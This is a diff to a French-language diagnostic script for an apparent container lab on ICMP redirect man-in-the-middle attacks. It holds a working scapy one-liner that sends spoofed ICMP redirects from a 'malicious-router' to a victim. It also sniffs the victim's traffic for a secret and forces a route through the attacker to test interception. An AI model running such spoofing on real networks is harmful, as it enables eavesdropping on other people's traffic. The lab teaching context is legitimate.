@@ -47,16 +47,22 @@ else
   ko "secret non capture"; echo "$OUT" | tail -3
   echo "----- DIAGNOSTIC -----"
   docker exec -d malicious-router-10.9.0.111 sh -c 'sysctl -w net.ipv4.ip_forward=1 net.ipv4.conf.all.send_redirects=0 net.ipv4.conf.eth0.send_redirects=0 >/dev/null 2>&1; python3 -c "
-from scapy.all import IP,ICMP,TCP,send
+from scapy.all import IP,ICMP,send
 import time
-p=IP(src=\"10.9.0.11\",dst=\"10.9.0.5\")/ICMP(type=5,code=1,gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\",dst=\"192.168.60.5\")/TCP(dport=7070,flags=\"S\")
+p=IP(src=\"10.9.0.11\",dst=\"10.9.0.5\")/ICMP(type=5,code=1,gw=\"10.9.0.111\")/IP(src=\"10.9.0.5\",dst=\"192.168.60.5\")/ICMP()
 [ (send(p,verbose=0),time.sleep(0.5)) for _ in range(40) ]"' || true
   echo "ICMP recu par la victime pendant l'envoi (6s) :"; docker exec victim-10.9.0.5 timeout 6 tcpdump -i eth0 -nn 'icmp' 2>&1 | grep -iE "redirect|ICMP" | head -4 || true
   echo "compteurs ICMP victime (ligne de valeurs) :"; docker exec victim-10.9.0.5 sh -c "grep '^Icmp:' /proc/net/snmp | tail -1" 2>&1 || true
   echo "route victime -> 192.168.60.5 :"; docker exec victim-10.9.0.5 ip route get 192.168.60.5 2>&1 | head -2 || true
   echo "cache de routage victime :"; docker exec victim-10.9.0.5 ip route show cache 2>&1 | head -5 || true
   echo "accept_redirects victime (all/eth0) :"; docker exec victim-10.9.0.5 sh -c 'cat /proc/sys/net/ipv4/conf/all/accept_redirects /proc/sys/net/ipv4/conf/eth0/accept_redirects' 2>&1 || true
-  echo "tcpdump 6s routeur malveillant (tcp 7070) :"; docker exec malicious-router-10.9.0.111 timeout 7 tcpdump -i eth0 -nn 'tcp port 7070' 2>&1 | head -12 || true
+  echo "voisin 10.9.0.111 vu par la victime :"; docker exec victim-10.9.0.5 ip neigh show 2>&1 | grep -i "10.9.0.111" || echo "  (aucune entree)"
+  echo "----- TEST D'ISOLATION : route posee manuellement (ce que ferait la redirection) -----"
+  docker exec victim-10.9.0.5 ip route replace 192.168.60.5/32 via 10.9.0.111 2>&1 || true
+  echo "route victime apres pose manuelle :"; docker exec victim-10.9.0.5 ip route get 192.168.60.5 2>&1 | head -1 || true
+  ISO=$(docker exec malicious-router-10.9.0.111 timeout 8 tcpdump -i eth0 -nnA 'tcp port 7070' 2>/dev/null | grep -a "icmp-mitm-secret" | head -1 || true)
+  if [ -n "$ISO" ]; then echo "  [ISOLATION OK] le secret transite par le routeur malveillant quand la route pointe vers lui : la chaine MITM est saine."; else echo "  [ISOLATION KO] meme avec la route posee, rien ne transite."; fi
+  docker exec victim-10.9.0.5 ip route del 192.168.60.5/32 via 10.9.0.111 2>&1 || true
 fi
 
 echo
